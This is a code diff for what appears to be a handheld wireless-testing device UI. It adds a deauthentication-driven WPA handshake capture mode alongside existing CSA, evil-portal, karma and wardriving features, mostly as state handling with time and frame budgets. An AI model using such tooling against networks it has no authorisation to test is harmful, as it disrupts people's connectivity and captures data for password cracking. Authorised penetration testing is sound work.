     attack_last_burst_tick_ = lv_tick_get();
     try {
-        if (attack_kind_ == AttackKind::Deauth) {
+        if (attack_kind_ == AttackKind::Deauth || attack_kind_ == AttackKind::Handshake) {
             if (attack_deauth_targets_.empty()) { request_attack_stop("Target list unavailable"); return; }
             const auto bssid = attack_deauth_bssid_;
             const auto target = attack_deauth_targets_[attack_target_index_];
+            const bool handshake = attack_kind_ == AttackKind::Handshake;
             attack_target_index_ = (attack_target_index_ + 1) % attack_deauth_targets_.size();
-            attack_job_ = std::async(std::launch::async, [session, bssid, target] {
+            attack_job_ = std::async(std::launch::async, [session, bssid, target, handshake, session_epoch] {
                 AttackTaskResult result;
                 result.task = AttackTask::Burst;
+                result.session_epoch = session_epoch;
                 result.expected = target == "ff:ff:ff:ff:ff:ff" ? 3u : 6u;
-                result.reply = session->deauthenticate(bssid, target, 3);
+                result.reply = handshake ? session->handshake_deauthenticate(bssid, target, 3) :
+                                           session->deauthenticate(bssid, target, 3);
                 return result;
             });
         } else {
             if (attack_csa_targets_.empty()) { request_attack_stop("Target list unavailable"); return; }
             const auto target = attack_csa_targets_[attack_target_index_];
             attack_target_index_ = (attack_target_index_ + 1) % attack_csa_targets_.size();
-            attack_job_ = std::async(std::launch::async, [session, target] {
+            attack_job_ = std::async(std::launch::async, [session, target, session_epoch] {
                 AttackTaskResult result;
                 result.task = AttackTask::Burst;
+                result.session_epoch = session_epoch;
                 result.expected = 6;
                 result.reply = session->tune(target.frequency_mhz);
                 if (result.reply == "OK")
@@ -630,47 +1142,91 @@ void BaseViewModel::launch_attack_burst() {
             });
         }
     } catch (const std::system_error&) {
+        handshake_switch_pending_ = false;
         attack_state_ = AttackState::Stopping;
         attack_terminal_state_ = AttackState::Error;
         attack_detail_ = "Attack worker unavailable";
     }
 }
 
-void BaseViewModel::launch_attack_end() {
-    if (attack_job_.valid() || attack_kind_ == AttackKind::None) return;
+void BaseViewModel::launch_handshake_pause_end() {
+    if (attack_job_.valid() || attack_kind_ != AttackKind::Handshake ||
+        attack_state_ != AttackState::Pausing) return;
     auto* session = &monitor_session_for(attack_adapter_id_);
+    const auto session_epoch = attack_session_epoch_;
     try {
-        attack_job_ = std::async(std::launch::async, [session] {
+        attack_job_ = std::async(std::launch::async, [session, session_epoch] {
             AttackTaskResult result;
-            result.task = AttackTask::End;
+            result.task = AttackTask::PauseEnd;
+            result.session_epoch = session_epoch;
             result.reply = session->end_attack();
             return result;
         });
     } catch (const std::system_error&) {
-        finish_attack_session(AttackState::Error, "Could not end attack session");
+        attack_state_ = AttackState::Stopping;
+        attack_terminal_state_ = AttackState::Error;
+        attack_detail_ = "Could not end bounded deauth arm";
+    }
+}
+
+void BaseViewModel::launch_attack_end() {
+    if (attack_job_.valid() || attack_kind_ == AttackKind::None) return;
+    auto* session = &monitor_session_for(attack_adapter_id_);
+    const auto kind = attack_kind_;
+    const auto session_epoch = attack_session_epoch_;
+    try {
+        attack_job_ = std::async(std::launch::async, [this, session, kind, session_epoch] {
+            AttackTaskResult result;
+            result.task = AttackTask::End;
+            result.session_epoch = session_epoch;
+            result.reply = kind == AttackKind::Handshake ?
+                session->finish_handshake() : session->end_attack();
+            if (kind == AttackKind::Handshake) {
+                result.has_capture_result = true;
+                result.capture_result = pcap_capture_.finalize();
+            }
+            return result;
+        });
+    } catch (const std::system_error&) {
+        handshake_switch_pending_ = false;
+        attack_state_ = AttackState::Stopping;
+        attack_terminal_state_ = AttackState::Error;
+        attack_detail_ = "Could not start cleanup worker; retrying";
+        publish_wifi_scan();
     }
 }
 
 void BaseViewModel::launch_attack_recovery(const std::string& failure) {
     if (attack_job_.valid() || attack_kind_ == AttackKind::None) return;
+    handshake_switch_pending_ = false;
     attack_state_ = AttackState::Stopping;
     attack_terminal_state_ = AttackState::Error;
     attack_detail_ = failure + "\nRecovering monitor helper";
     auto* session = &monitor_session_for(attack_adapter_id_);
     const auto restart = attack_monitor_app_owned_;
     const auto interface_name = attack_interface_name_;
+    const auto kind = attack_kind_;
+    const auto session_epoch = attack_session_epoch_;
+    const auto identity = attack_monitor_identity_;
     try {
-        attack_job_ = std::async(std::launch::async, [session, restart, interface_name] {
+        attack_job_ = std::async(std::launch::async,
+            [this, session, restart, interface_name, identity, kind, session_epoch] {
             AttackTaskResult result;
             result.task = AttackTask::Recover;
-            (void)session->end_attack();
+            result.session_epoch = session_epoch;
+            if (kind == AttackKind::Handshake) (void)session->finish_handshake();
+            else (void)session->end_attack();
+            if (kind == AttackKind::Handshake) {
+                result.has_capture_result = true;
+                result.capture_result = pcap_capture_.finalize();
+            }
             const auto stopped = session->stop();
             if (!restart) { result.reply = stopped; return result; }
             if (interface_name.empty()) {
                 result.reply = "Recovery restart failed: adapter interface unavailable";
                 return result;
             }
-            const auto started = session->start(interface_name);
+            const auto started = session->start(identity);
             result.monitor_restarted = started == "Monitor on";
             result.reply = result.monitor_restarted ?
                 (stopped == "Monitor off" ? "Monitor helper restarted" :
@@ -679,45 +1235,70 @@ void BaseViewModel::launch_attack_recovery(const std::string& failure) {
             return result;
         });
     } catch (const std::system_error&) {
-        finish_attack_session(AttackState::Error, failure + "\nRecovery worker unavailable");
+        handshake_switch_pending_ = false;
+        attack_state_ = AttackState::Stopping;
+        attack_terminal_state_ = AttackState::Error;
+        attack_detail_ = failure + "\nRecovery worker unavailable; retrying cleanup";
+        publish_wifi_scan();
     }
 }
 
 void BaseViewModel::request_attack_stop(const std::string& reason) {
     if (attack_kind_ == AttackKind::None || attack_state_ == AttackState::Stopping) return;
+    handshake_switch_pending_ = false;
     attack_state_ = AttackState::Stopping;
     attack_terminal_state_ = AttackState::Stopped;
     attack_detail_ = reason;
     if (!attack_job_.valid()) launch_attack_end();
     if (attack_kind_ == AttackKind::Deauth) deauth_message_ = attack_progress();
+    else if (attack_kind_ == AttackKind::Handshake) handshake_message_ = attack_progress();
     else csa_message_ = attack_progress();
+    publish_wifi_scan();
+}
+
+void BaseViewModel::request_handshake_pause(const std::string& reason) {
+    if (attack_kind_ != AttackKind::Handshake || attack_state_ != AttackState::Running) return;
+    attack_state_ = AttackState::Pausing;
+    attack_detail_ = reason;
+    if (!attack_job_.valid()) launch_handshake_pause_end();
+    handshake_message_ = attack_progress();
     publish_wifi_scan();
 }
 
 void BaseViewModel::finish_attack_session(AttackState state, const std::string& detail) {
     if (attack_kind_ == AttackKind::None) return;
+    handshake_switch_pending_ = false;
+    handshake_grant_active_ = false;
     attack_state_ = state;
     attack_detail_ = detail;
     const auto kind = attack_kind_;
     const auto final = attack_progress();
     if (kind == AttackKind::Deauth) { deauth_sent_ = true; deauth_message_ = final; }
+    else if (kind == AttackKind::Handshake) { handshake_finished_ = true; handshake_message_ = final; }
     else { csa_sent_ = true; csa_message_ = final; }
     attack_kind_ = AttackKind::None;
     attack_adapter_id_.clear();
     attack_interface_name_.clear();
+    attack_monitor_identity_ = {};
     attack_deauth_targets_.clear();
     attack_csa_targets_.clear();
     publish_wifi_scan();
+    if (quit_after_attack_) {
+        quit_after_attack_ = false;
+        quit_requested_subject_.set(true);
+    }
 }
 
 void BaseViewModel::update_attack_session() {
     if (attack_kind_ == AttackKind::None) return;
-    const auto expected_view = attack_kind_ == AttackKind::Deauth ? 18 : 20;
+    const auto expected_view = attack_kind_ == AttackKind::Deauth ? 18 :
+                               attack_kind_ == AttackKind::Handshake ? 25 : 20;
     if (attack_state_ != AttackState::Stopping &&
         (model_.current_page() != model::AppPage::WifiScan || wifi_view_ != expected_view ||
          model_.selected_adapter_id() != attack_adapter_id_))
         request_attack_stop("Session context changed");
-    if ((attack_state_ == AttackState::Starting || attack_state_ == AttackState::Running) &&
+    if (attack_kind_ != AttackKind::Handshake &&
+        (attack_state_ == AttackState::Starting || attack_state_ == AttackState::Running) &&
         lv_tick_elaps(attack_started_tick_) >= attack_granted_seconds_ * 1000u) {
         request_attack_stop("Maximum runtime reached");
         attack_terminal_state_ = AttackState::Timeout;
@@ -726,23 +1307,48 @@ void BaseViewModel::update_attack_session() {
         AttackTaskResult result;
         try { result = attack_job_.get(); }
         catch (const std::exception&) { launch_attack_recovery("Attack task failed"); return; }
-        if (result.task == AttackTask::Start) {
+        if (result.session_epoch != attack_session_epoch_) {
+            request_attack_stop("Stale attack result rejected");
+            attack_terminal_state_ = AttackState::Error;
+            return;
+        }
+        std::string capture_error;
+        if (result.has_capture_result) {
+            pcap_status_.set(result.capture_result.ok ? "P" : "PCAP!");
+            if (result.capture_result.ok)
+                pcap_message_ = "Saved " + std::to_string(result.capture_result.frames) +
+                    " frames to " + result.capture_result.path;
+            else {
+                capture_error = result.capture_result.error.empty() ?
+                    "PCAP finalization failed" : result.capture_result.error;
+                pcap_message_ = capture_error;
+                attack_terminal_state_ = AttackState::Error;
+            }
+            refresh_pcap_files();
+        }
+        if (result.task == AttackTask::Start || result.task == AttackTask::Rearm) {
             unsigned seconds{}, frames{};
             const bool valid = platform::parse_attack_grant(result.reply, seconds, frames);
             if (!valid) {
-                const auto failure = (attack_kind_ == AttackKind::Csa ? "CSA start failed: " : "Deauth start failed: ") + result.reply;
+                const auto failure = (attack_kind_ == AttackKind::Csa ? "CSA start failed: " :
+                    attack_kind_ == AttackKind::Handshake ? "Handshake start failed: " : "Deauth start failed: ") + result.reply;
                 if (attack_reply_poisoned(result.reply) || attack_reply_poisoned(result.cleanup_reply))
-                    launch_attack_recovery(failure);
-                else finish_attack_session(AttackState::Error, failure +
+                    launch_attack_recovery(failure);                else finish_attack_session(AttackState::Error, failure +
                     (result.cleanup_reply.empty() || result.cleanup_reply == "ATTACK ENDED" ? "" :
-                     "\nCleanup failed: " + result.cleanup_reply));
+                     "\nCleanup failed: " + result.cleanup_reply) +
+                    (capture_error.empty() ? "" : "\n" + capture_error));
                 return;
             }
             attack_granted_seconds_ = seconds;
             attack_granted_frames_ = frames;
+            if (attack_kind_ == AttackKind::Handshake) handshake_grant_active_ = true;
             if (attack_state_ == AttackState::Stopping) launch_attack_end();
             else {
                 attack_state_ = AttackState::Running;
+                if (attack_kind_ == AttackKind::Handshake) {
+                    pcap_status_.set("REC HS");
+                    if (result.task == AttackTask::Rearm) attack_arm_accepted_ = 0;
+                }
                 attack_started_tick_ = lv_tick_get();
                 // Always honor a full app-side cadence interval after a new
                 // grant. The helper intentionally carries its last-burst time
@@ -753,10 +1359,17 @@ void BaseViewModel::update_attack_session() {
             unsigned accepted{};
             bool partial{};
             const bool valid = platform::parse_transmit_reply(result.reply, result.expected, accepted, partial);
-            if (valid) attack_accepted_ += accepted;
+            if (valid) {
+                attack_accepted_ += accepted;
+                if (attack_kind_ == AttackKind::Handshake) attack_arm_accepted_ += accepted;
+            }
             if (!valid) {
-                if (attack_reply_poisoned(result.reply)) launch_attack_recovery(result.reply);
+                if (attack_kind_ == AttackKind::Handshake &&
+                    (result.reply == "Transmit helper timeout" || result.reply == "Attack window expired"))
+                    request_handshake_pause("Per-arm time budget exhausted");
+                else if (attack_reply_poisoned(result.reply)) launch_attack_recovery(result.reply);
                 else {
+                    handshake_switch_pending_ = false;
                     attack_state_ = AttackState::Stopping;
                     attack_terminal_state_ = AttackState::Error;
                     attack_detail_ = result.reply;
@@ -765,6 +1378,7 @@ void BaseViewModel::update_attack_session() {
                 return;
             }
             if (partial) {
+                handshake_switch_pending_ = false;
                 attack_state_ = AttackState::Stopping;
                 attack_terminal_state_ = AttackState::Error;
                 attack_detail_ = "Partial kernel transmit " + std::to_string(accepted) + "/" +
@@ -773,14 +1387,39 @@ void BaseViewModel::update_attack_session() {
                 return;
             }
             if (attack_state_ == AttackState::Stopping) launch_attack_end();
+            else if (attack_state_ == AttackState::Pausing) launch_handshake_pause_end();
+            else if (attack_kind_ == AttackKind::Handshake && handshake_switch_pending_)
+                apply_handshake_switch();
+            if (attack_kind_ == AttackKind::Handshake && attack_state_ == AttackState::Running &&
+                attack_arm_accepted_ >= attack_granted_frames_)
+                request_handshake_pause("Per-arm frame budget exhausted");
+        } else if (result.task == AttackTask::PauseEnd) {
+            if (result.reply != "ATTACK ENDED") {
+                if (attack_reply_poisoned(result.reply)) launch_attack_recovery("Attack pause failed: " + result.reply);
+                else {
+                    attack_state_ = AttackState::Stopping;
+                    attack_terminal_state_ = AttackState::Error;
+                    attack_detail_ += "\nPause failed: " + result.reply;
+                    launch_attack_end();
+                }
+                return;
+            }
+            handshake_grant_active_ = false;
+            if (attack_state_ == AttackState::Stopping) { launch_attack_end(); return; }
+            attack_state_ = AttackState::WaitingRearm;
+            pcap_status_.set("REC HS");
+            if (handshake_switch_pending_) apply_handshake_switch();
+            handshake_message_ = attack_progress();
         } else if (result.task == AttackTask::End) {
             if (result.reply != "ATTACK ENDED" && attack_reply_poisoned(result.reply)) {
                 launch_attack_recovery("Attack stop failed: " + result.reply);
                 return;
             }
-            const auto detail = result.reply == "ATTACK ENDED" ? attack_detail_ :
+            auto detail = result.reply == "ATTACK ENDED" ? attack_detail_ :
                 attack_detail_ + (attack_detail_.empty() ? "" : "\n") + "Stop failed: " + result.reply;
-            finish_attack_session(result.reply == "ATTACK ENDED" ? attack_terminal_state_ : AttackState::Error, detail);
+            if (!capture_error.empty()) detail += (detail.empty() ? "" : "\n") + capture_error;
+            finish_attack_session(result.reply == "ATTACK ENDED" && capture_error.empty() ?
+                                  attack_terminal_state_ : AttackState::Error, detail);
             return;
         } else {
             if (result.monitor_restarted) {
@@ -790,15 +1429,36 @@ void BaseViewModel::update_attack_session() {
                 active_monitor_ids_.erase(attack_adapter_id_);
                 if (monitor_owner_ == attack_adapter_id_) monitor_owner_.clear();
             }
-            finish_attack_session(AttackState::Error, attack_detail_ + "\n" + result.reply);
+            finish_attack_session(AttackState::Error, attack_detail_ + "\n" + result.reply +
+                                  (capture_error.empty() ? "" : "\n" + capture_error));
             return;
         }
     }
+    if (attack_kind_ == AttackKind::Handshake && attack_state_ != AttackState::Stopping) {
+        const auto elapsed = lv_tick_elaps(attack_started_tick_) / 1000u;
+        const auto target = pcap_capture_.handshake_target_summary();
+        switch (platform::pcap::handshake_decision(pcap_capture_.failed(),
+                target.complete, elapsed, attack_granted_seconds_)) {
+            case platform::pcap::HandshakeDecision::Error:
+                request_attack_stop("PCAP capture failed"); attack_terminal_state_ = AttackState::Error; return;
+            case platform::pcap::HandshakeDecision::Complete:
+                handshake_completed_station_ = target.completion_station;
+                request_attack_stop("Coherent M1-M4 handshake captured for " +
+                                    handshake_completed_station_); return;
+            case platform::pcap::HandshakeDecision::Timeout: break;
+            case platform::pcap::HandshakeDecision::Continue: break;
+        }
+    }
     if (attack_state_ == AttackState::Stopping && !attack_job_.valid()) launch_attack_end();
-    else if (attack_state_ == AttackState::Running && !attack_job_.valid()) launch_attack_burst();
+    else if (attack_state_ == AttackState::Pausing && !attack_job_.valid()) launch_handshake_pause_end();
+    else if (attack_state_ == AttackState::Running && !attack_job_.valid()) {
+        if (attack_kind_ == AttackKind::Handshake && handshake_switch_pending_) apply_handshake_switch();
+        if (attack_state_ == AttackState::Running && !attack_job_.valid()) launch_attack_burst();
+    }
     if (attack_kind_ != AttackKind::None) {
         const auto status = attack_progress();
         if (attack_kind_ == AttackKind::Deauth) deauth_message_ = status;
+        else if (attack_kind_ == AttackKind::Handshake) handshake_message_ = status;
         else csa_message_ = status;
         publish_wifi_scan();
     }
@@ -1711,8 +2371,7 @@ void BaseViewModel::update_gps_tool() {
         gps_tool_message_ = "Recording; waiting for GPS fix";
     }
     gps_tool_generation_.set(gps_tool_generation_.value() + 1);
-}
-void BaseViewModel::add_wardrive_sighting(bool bluetooth, const std::string& name, const std::string& address) {
+}void BaseViewModel::add_wardrive_sighting(bool bluetooth, const std::string& name, const std::string& address) {
     if (wardrive_sightings_.size() == 16) wardrive_sightings_.pop_front();
     wardrive_sightings_.push_back({bluetooth, name, address});
 }
@@ -2005,28 +2664,72 @@ void BaseViewModel::recon_back() {
 
 void BaseViewModel::show_pcap_files_page() {
     stop_wifi_capture();
+    pcap_view_ = PcapView::Categories;
     refresh_pcap_files();
     pcap_details_ = false;
-    pcap_view_ = PcapView::Files;
     model_.set_current_page(model::AppPage::PcapFiles);
     publish_navigation();
 }
 
 void BaseViewModel::refresh_pcap_files() {
-    pcap_files_ = platform::pcap::list_files();
-    if (pcap_cursor_ >= pcap_files_.size()) pcap_cursor_ = pcap_files_.empty() ? 0 : pcap_files_.size() - 1;
+    const auto selected = selected_pcap_name();
+    pcap_all_files_ = platform::pcap::list_files();
+    pcap_files_.clear();
+    for (const auto& file : pcap_all_files_)
+        if (pcap_category_ == platform::pcap::Category::All || file.category == pcap_category_)
+            pcap_files_.push_back(file);
+    const auto found = std::find_if(pcap_files_.begin(), pcap_files_.end(),
+                                    [&](const auto& file) { return file.name == selected; });
+    if (found != pcap_files_.end()) pcap_cursor_ = static_cast<std::size_t>(found - pcap_files_.begin());
+    else if (pcap_cursor_ >= pcap_files_.size()) pcap_cursor_ = pcap_files_.empty() ? 0 : pcap_files_.size() - 1;
     pcap_files_generation_.set(pcap_files_generation_.value() + 1);
 }
 
+void BaseViewModel::move_pcap_category(int direction) {
+    if (pcap_view_ != PcapView::Categories || !direction) return;
+    const int current = static_cast<int>(pcap_category_);
+    const int next = direction > 0 ? (current == 5 ? 0 : current + 1) :
+                                     (current == 0 ? 5 : current - 1);
+    pcap_category_ = static_cast<platform::pcap::Category>(next);
+    pcap_files_generation_.set(pcap_files_generation_.value() + 1);
+}
+
+void BaseViewModel::open_pcap_category() {
+    if (pcap_view_ != PcapView::Categories) return;
+    pcap_view_ = PcapView::Files;
+    pcap_cursor_ = 0;
+    pcap_files_.clear();
+    refresh_pcap_files();
+}
+
+void BaseViewModel::pcap_files_back() {
+    if (pcap_view_ != PcapView::Files) return;
+    pcap_details_ = false;
+    pcap_view_ = PcapView::Categories;
+    pcap_files_generation_.set(pcap_files_generation_.value() + 1);
+}
+
+std::size_t BaseViewModel::pcap_category_count(platform::pcap::Category category) const {
+    if (category == platform::pcap::Category::All) return pcap_all_files_.size();
+    return static_cast<std::size_t>(std::count_if(pcap_all_files_.begin(), pcap_all_files_.end(),
+        [category](const auto& file) { return file.category == category; }));
+}
+
+std::size_t BaseViewModel::pcap_complete_handshake_count() const {
+    return static_cast<std::size_t>(std::count_if(pcap_all_files_.begin(), pcap_all_files_.end(),
+        [](const auto& file) { return file.category == platform::pcap::Category::Handshake &&
+                                    file.handshake == platform::pcap::HandshakeStatus::Complete; }));
+}
+
 void BaseViewModel::move_pcap_file(int direction) {
-    if (pcap_files_.empty() || pcap_details_) return;
+    if (pcap_view_ != PcapView::Files || pcap_files_.empty() || pcap_details_) return;
     if (direction < 0 && pcap_cursor_) --pcap_cursor_;
     if (direction > 0 && pcap_cursor_ + 1 < pcap_files_.size()) ++pcap_cursor_;
     pcap_files_generation_.set(pcap_files_generation_.value() + 1);
 }
 
 void BaseViewModel::toggle_pcap_details() {
-    if (pcap_files_.empty()) return;
+    if (pcap_view_ != PcapView::Files || pcap_files_.empty()) return;
     pcap_details_ = !pcap_details_;
     pcap_files_generation_.set(pcap_files_generation_.value() + 1);
 }
@@ -2051,11 +2754,13 @@ std::string BaseViewModel::delete_selected_pcap() {
 
 void BaseViewModel::pcap_show_export_devices(bool all) {
     pcap_export_files_.clear();
-    if (all) pcap_export_files_ = pcap_files_;
-    else if (pcap_cursor_ < pcap_files_.size()) pcap_export_files_.push_back(pcap_files_[pcap_cursor_]);
+    if (all) pcap_export_files_ = pcap_all_files_;
+    else if (pcap_view_ == PcapView::Files && pcap_cursor_ < pcap_files_.size())
+        pcap_export_files_.push_back(pcap_files_[pcap_cursor_]);
     if (pcap_export_files_.empty()) { pcap_message_ = "No captures to export"; return; }
     pcap_export_all_ = all;
     pcap_export_conflict_ = platform::portal::PcapConflict::Skip;
+    pcap_export_return_view_ = pcap_view_;
     pcap_view_ = PcapView::Devices;
     pcap_details_ = false;
     pcap_device_cursor_ = 0;
@@ -2156,7 +2861,7 @@ void BaseViewModel::pcap_export_activate() {
 void BaseViewModel::pcap_export_back() {
     if (pcap_export_job_.valid()) { pcap_cancel_export(); return; }
     if (pcap_mount_job_.valid() || pcap_devices_job_.valid()) return;
-    pcap_view_ = PcapView::Files;
+    pcap_view_ = pcap_export_return_view_;
     pcap_message_.clear();
     pcap_export_result_visible_ = false;
     pcap_files_generation_.set(pcap_files_generation_.value() + 1);
@@ -2362,6 +3067,7 @@ bool BaseViewModel::prepare_evil_portal_radio(const platform::wireless::AdapterI
     if (!active_monitor_ids_.count(adapter.stable_id)) return true;
     evil_portal_restore_monitor_id_ = adapter.stable_id;
     evil_portal_restore_monitor_name_ = adapter.interface_name;
+    evil_portal_restore_monitor_identity_ = monitor_identity(adapter, false);
     const auto result = monitor_session_for(adapter.stable_id).stop();
     active_monitor_ids_.erase(adapter.stable_id);
     if (monitor_owner_ == adapter.stable_id) monitor_owner_.clear();
@@ -2375,8 +3081,9 @@ bool BaseViewModel::prepare_evil_portal_radio(const platform::wireless::AdapterI
 std::string BaseViewModel::restore_evil_portal_monitor() {
     if (evil_portal_restore_monitor_id_.empty()) return {};
     const auto id = std::exchange(evil_portal_restore_monitor_id_, {});
-    const auto name = std::exchange(evil_portal_restore_monitor_name_, {});
-    const auto result = monitor_session_for(id).start(name);
+    (void)std::exchange(evil_portal_restore_monitor_name_, {});
+    auto identity = std::exchange(evil_portal_restore_monitor_identity_, {});
+    const auto result = monitor_session_for(id).start(std::move(identity));
     if (result == "Monitor on") {
         active_monitor_ids_.insert(id);
         if (model_.selected_adapter_id() == id) monitor_owner_ = id;
@@ -2690,8 +3397,7 @@ void BaseViewModel::evil_portal_activate() {
                 evil_portal_view_ = EvilPortalView::LiveDetail;
             }
             break;
-        case EvilPortalView::LiveDetail:
-            evil_portal_view_ = EvilPortalView::Live;
+        case EvilPortalView::LiveDetail:            evil_portal_view_ = EvilPortalView::Live;
             break;
     }
     evil_portal_generation_.set(evil_portal_generation_.value() + 1);
@@ -2739,7 +3445,7 @@ void BaseViewModel::evil_portal_back() {
             if (evil_portal_karma_) { show_dashboard_page(); return; }
             if (evil_portal_from_ap_ && wifi_scan_detail_index_ < wifi_networks_.size()) {
                 stop_evil_portal_and_restore_monitor();
-                wifi_view_ = 4; wifi_operation_index_ = 7; wifi_scan_details_expanded_ = true;
+                wifi_view_ = 4; wifi_operation_index_ = static_cast<std::size_t>(ApOperation::EvilPortal); wifi_scan_details_expanded_ = true;
                 model_.set_current_page(model::AppPage::WifiScan);
                 publish_navigation(); publish_wifi_scan();
             } else show_dashboard_page();
@@ -3195,24 +3901,22 @@ void BaseViewModel::check_credentials(const std::string& service) {
 std::string BaseViewModel::toggle_pcap_capture() {
     if (pcap_storage_busy()) return "Wait for PCAP USB operation to finish";
     if (pcap_capture_.active()) {
-        const auto path = pcap_capture_.stop();
-        pcap_status_.set("P");
-        pcap_message_ = "Saved " + std::to_string(pcap_capture_.frames()) + " frames";
+        const auto result = pcap_capture_.finalize();
+        pcap_status_.set(result.ok ? "P" : "PCAP!");
+        pcap_message_ = result.ok ? "Saved " + std::to_string(result.frames) + " frames" :
+                                    (result.error.empty() ? "PCAP finalization failed" : result.error);
         refresh_pcap_files();
         if (model_.current_page() == model::AppPage::WifiScan) publish_wifi_scan();
-        return pcap_message_ + " to " + path;
+        return result.ok ? pcap_message_ + " to " + result.path : pcap_message_;
     }
     return start_pcap_capture({});
 }
 
 std::string BaseViewModel::start_pcap_capture(platform::pcap::Filter filter) {
     if (pcap_storage_busy()) return "Wait for PCAP USB operation to finish";
-    const auto warning = collection_warning(model::RadioRequirement::Monitor);
-    if (!warning.empty()) return warning;
-    if (monitor_job_.valid()) return "Radio mode is changing";
-    const int socket = monitor_session_for(model_.selected_adapter_id()).capture_socket();
-    if (socket < 0) return "Monitor capture unavailable";
-    const auto error = pcap_capture_.start(socket, model_.reserve_mib(), std::move(filter));
+    auto capture = acquire_monitor_capture();
+    if (capture.fd < 0) return capture.error.empty() ? "Monitor capture unavailable" : capture.error;
+    const auto error = pcap_capture_.start(capture.fd, model_.reserve_mib(), std::move(filter));
     if (!error.empty()) return error;
     const auto scope = pcap_capture_.filter().scope;
     pcap_status_.set(scope == platform::pcap::Scope::AccessPoint ? "REC AP" :
@@ -3246,7 +3950,7 @@ std::string BaseViewModel::toggle_selected_pcap_capture() {
     if (!mhz || std::find(wifi_frequencies_.begin(), wifi_frequencies_.end(), static_cast<unsigned>(mhz)) == wifi_frequencies_.end())
         return "AP channel not available";
     if (wifi_hop_job_.valid()) { wifi_hop_job_.wait(); wifi_hop_job_.get(); }
-    const auto tuned = monitor_session_for(model_.selected_adapter_id()).tune(static_cast<unsigned>(mhz));
+    const auto tuned = tune_monitor_recoverable(static_cast<unsigned>(mhz));
     if (tuned != "OK") return tuned;
     wifi_tuned_frequency_ = static_cast<unsigned>(mhz);
     wifi_tune_failed_frequency_ = 0;
@@ -3688,8 +4392,7 @@ void BaseViewModel::refresh_diagnostics() {
     system_info_.refresh_counts(diagnostics_snapshot_.network_interfaces.size(),
                                 diagnostics_snapshot_.usb_devices.size(),
                                 diagnostics_snapshot_.peripheral_nodes.size(),
-                                diagnostics_snapshot_.tools.size());
-    const auto summary = platform::diagnostics::dashboard_summary(diagnostics_snapshot_);
+                                diagnostics_snapshot_.tools.size());    const auto summary = platform::diagnostics::dashboard_summary(diagnostics_snapshot_);
     dashboard_summary_subject_.set(summary.c_str());
     publish_diagnostics();
     refresh_adapters();
@@ -3723,14 +4426,29 @@ void BaseViewModel::toggle_monitor() {
         const bool start = !active_monitor_ids_.count(adapter.stable_id);
         const auto name = adapter.interface_name;
         const auto id = adapter.stable_id;
+        auto identity = monitor_identity(adapter, false);
         auto* session = &monitor_session_for(id);
         monitor_owner_ = adapter.stable_id;
         try {
-            monitor_job_ = std::async(std::launch::async, [session, name, start] {
-                return start ? session->start(name) : session->stop();
+            monitor_job_ = std::async(std::launch::async, [session, identity, start] {
+                MonitorJobResult result;
+                result.message = start ? session->start(identity) : session->stop();
+                auto live = platform::wireless::enumerate_identity();
+                const auto adapter = std::find_if(live.adapters.begin(), live.adapters.end(), [&](const auto& item) {
+                    return item.stable_id == identity.stable_id && monitor_identity(item, start) == identity;
+                });
+                const auto health = session->health();
+                result.generation = health.generation;
+                result.confirmed = adapter != live.adapters.end() &&
+                    adapter->monitor_status == (start ? "On" : "Off") &&
+                    (!start || (health.ready && health.identity == identity));
+                if (adapter != live.adapters.end()) result.adapter = *adapter;
+                if (!result.confirmed && start) (void)session->stop();
+                return result;
             });
             monitor_pending_id_ = id;
             monitor_pending_name_ = name;
+            monitor_pending_ifindex_ = adapter.ifindex;
             monitor_target_on_ = start;
             monitor_started_tick_ = lv_tick_get();
             monitor_status_tick_ = 0;
@@ -3738,6 +4456,7 @@ void BaseViewModel::toggle_monitor() {
         } catch (const std::system_error&) {
             if (start) monitor_owner_.clear();
             monitor_pending_name_.clear();
+            monitor_pending_ifindex_.clear();
             adapter_error_ = "Cannot switch mode now";
         }
     }
@@ -3920,13 +4639,15 @@ void BaseViewModel::run_wardrive_capture(std::vector<platform::wireless::Adapter
             radio.session = active->second;
         else {
             radio.lease = std::make_unique<platform::MonitorSession>();
-            if (radio.lease->start(adapter.interface_name) != "Monitor on") continue;
+            auto identity = monitor_identity(adapter, adapter.monitor_status == "On");
+            if (radio.lease->start(identity) != "Monitor on") continue;
             radio.session = radio.lease.get();
         }
         radio.capture = radio.session->capture_socket();
         if (radio.capture < 0 && !radio.lease) {
             radio.lease = std::make_unique<platform::MonitorSession>();
-            if (radio.lease->start(adapter.interface_name) == "Monitor on") {
+            auto identity = monitor_identity(adapter, adapter.monitor_status == "On");
+            if (radio.lease->start(identity) == "Monitor on") {
                 radio.session = radio.lease.get();
                 radio.capture = radio.session->capture_socket();
             }
@@ -4032,6 +4753,9 @@ void BaseViewModel::start_wifi_scan(bool clear_results) {
     }
     stop_wifi_capture();
     if (remote_session_) { remote_view_ = 0; remote_detail_tab_ = 0; }
+    const auto recovered = reconcile_selected_monitor();
+    if (!recovered.empty()) { wifi_scan_error_ = recovered; publish_wifi_scan(); return; }
+    apply_pending_monitor_reconcile();
     const auto selected = std::find_if(adapters_.begin(), adapters_.end(), [&](const auto& adapter) {
         return adapter.stable_id == model_.selected_adapter_id();
     });
@@ -4056,9 +4780,10 @@ void BaseViewModel::start_wifi_scan(bool clear_results) {
         publish_wifi_scan();
         return;
     }
-    const int capture = monitor_session_for(model_.selected_adapter_id()).capture_socket();
+    const auto acquired = acquire_monitor_capture();
+    const int capture = acquired.fd;
     if (capture < 0) {
-        wifi_scan_error_ = "Monitor capture unavailable";
+        wifi_scan_error_ = acquired.error.empty() ? "Monitor capture unavailable" : acquired.error;
         publish_wifi_scan();
         return;
     }
@@ -4328,6 +5053,8 @@ void BaseViewModel::previous_wifi_scan_page() {
     if (wifi_view_ == 20) { if (csa_cursor_) --csa_cursor_; publish_wifi_scan(); return; }
     if (wifi_view_ == 17) { if (deauth_target_cursor_) --deauth_target_cursor_; publish_wifi_scan(); return; }
     if (wifi_view_ == 18) return;
+    if (wifi_view_ == 24) { if (handshake_cursor_) --handshake_cursor_; publish_wifi_scan(); return; }
+    if (wifi_view_ == 25) { request_handshake_switch(-1); return; }
     if (wifi_view_ == 11) { if (pineapple_cursor_) --pineapple_cursor_; publish_wifi_scan(); return; }
     if (wifi_view_ == 12) { if (pineapple_action_cursor_) --pineapple_action_cursor_; publish_wifi_scan(); return; }
     if (wifi_view_ == 15) { if (wifi_feed_offset_ + 1 < wifi_feed_frames_.size()) ++wifi_feed_offset_; publish_wifi_scan(); return; }
@@ -4376,6 +5103,11 @@ void BaseViewModel::next_wifi_scan_page() {
         publish_wifi_scan(); return;
     }
     if (wifi_view_ == 18) return;
